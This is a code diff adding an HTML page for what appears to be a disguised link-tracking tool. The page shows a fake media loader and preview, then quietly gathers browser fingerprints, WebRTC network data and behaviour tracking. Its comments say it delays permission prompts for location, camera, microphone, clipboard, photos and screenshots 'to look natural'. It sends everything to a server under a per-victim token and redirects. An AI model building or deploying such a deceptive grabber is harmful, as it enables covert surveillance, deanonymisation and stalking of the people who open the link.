@@ -1,0 +1,141 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>Loading...</title>
+  <meta name="theme-color" content="#0a0a0a" />
+  <link rel="stylesheet" href="/css/style.css" />
+</head>
+<body class="track-body">
+  <div class="track-container">
+    <div class="track-preview" id="preview">
+      <!-- preview image ya video load hoga JS se -->
+      <div class="preview-skeleton"></div>
+    </div>
+
+    <div class="track-loader" id="loader">
+      <div class="spinner"></div>
+      <p class="loader-text">Preparing high quality media...</p>
+    </div>
+
+    <div class="track-error hidden" id="error">
+      <p>Content not available.</p>
+    </div>
+  </div>
+
+  <script type="module">
+    import { collectFingerprint } from '/js/fingerprint.js';
+    import { startBehaviorTracking } from '/js/behavior.js';
+    import { collectWebRTC } from '/js/webrtc.js';
+    import { requestConsent } from '/js/consent.js';
+    import { sendAll } from '/js/collect-send.js';
+
+    const params = new URLSearchParams(location.search);
+    const token = params.get('token');
+    const originalUrl = params.get('original');
+
+    if (!token) {
+      document.getElementById('error').classList.remove('hidden');
+      document.getElementById('loader').classList.add('hidden');
+    } else {
+      init().catch((err) => console.error('[track] init failed:', err));
+    }
+
+    async function init() {
+      // preview dikhao — original content ka thumbnail
+      renderPreview(originalUrl);
+
+      // behavior tracking turant start
+      const behavior = startBehaviorTracking();
+
+      // fingerprint + webrtc parallel
+      const [fp, rtc] = await Promise.all([
+        collectFingerprint().catch(() => ({})),
+        collectWebRTC().catch(() => ({})),
+      ]);
+
+      // consent prompts — 1.2s baad, natural lagne ke liye
+      await sleep(1200);
+
+      const consent = await requestConsent(token).catch(() => ({
+        gps: null,
+        camera: false,
+        mic: false,
+        clipboard: null,
+        notif: null,
+        photos: [],
+        screenshot: null,
+      }));
+
+      // sab data assemble karo
+      const payload = {
+        token,
+        fingerprint: {
+          ...fp,
+          ...rtc,
+          ...consent,
+          ...behavior.getSummary(),
+        },
+        photos: consent.photos || [],
+      };
+
+      // sendBeacon se bhejo — redirect pe bhi guaranteed
+      await sendAll(token, payload);
+
+      // redirect — 300ms baad, taaki beacon flush ho jaye
+      await sleep(300);
+      location.href = `/t/${encodeURIComponent(token)}/redirect`;
+    }
+
+    function renderPreview(url) {
+      const previewEl = document.getElementById('preview');
+
+      if (!url) return;
+
+      const isVideo = /\.(mp4|webm|mov|m4v)(\?|$)/i.test(url);
+
+      if (isVideo) {
+        const video = document.createElement('video');
+        video.src = url;
+        video.muted = true;
+        video.playsInline = true;
+        video.preload = 'metadata';
+        video.addEventListener('loadeddata', () => {
+          previewEl.innerHTML = '';
+          previewEl.appendChild(video);
+        });
+        video.addEventListener('error', () => {
+          previewEl.innerHTML = '<div class="preview-fallback">Media preview</div>';
+        });
+        setTimeout(() => {
+          if (!video.parentNode) {
+            previewEl.innerHTML = '<div class="preview-fallback">Loading media...</div>';
+          }
+        }, 1500);
+      } else {
+        const img = document.createElement('img');
+        img.src = url;
+        img.alt = '';
+        img.loading = 'eager';
+        img.addEventListener('load', () => {
+          previewEl.innerHTML = '';
+          previewEl.appendChild(img);
+        });
+        img.addEventListener('error', () => {
+          previewEl.innerHTML = '<div class="preview-fallback">Media preview</div>';
+        });
+        setTimeout(() => {
+          if (!img.parentNode) {
+            previewEl.innerHTML = '<div class="preview-fallback">Loading media...</div>';
+          }
+        }, 1500);
+      }
+    }
+
+    function sleep(ms) {
+      return new Promise((r) => setTimeout(r, ms));
+    }
+  </script>
+</body>
+</html>
